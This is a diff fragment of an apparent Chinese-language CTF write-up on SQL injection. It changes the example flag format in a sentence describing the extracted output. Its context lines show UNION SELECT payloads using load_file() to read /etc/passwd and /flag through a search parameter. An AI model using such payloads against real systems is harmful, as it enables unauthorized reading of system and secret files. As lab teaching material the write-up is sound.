@@ -87,7 +87,7 @@ search=' union select 1,2,3,4,5,6,7,8,load_file('/etc/passwd')%23
 search=' union select 1,2,3,4,5,6,7,8,load_file('/flag')%23
 ```
 
-示例读取结果中，`/etc/passwd` 的 `root:x:0:0:root:/root:/bin/bash` 等行直接出现在商品列表；`/flag` 内容（形如 `dart{...}`）出现在商品名/描述处。
+示例读取结果中，`/etc/passwd` 的 `root:x:0:0:root:/root:/bin/bash` 等行直接出现在商品列表；`/flag` 内容（形如 `flag{...}`）出现在商品名/描述处。
 
 ## 变体与关联
 
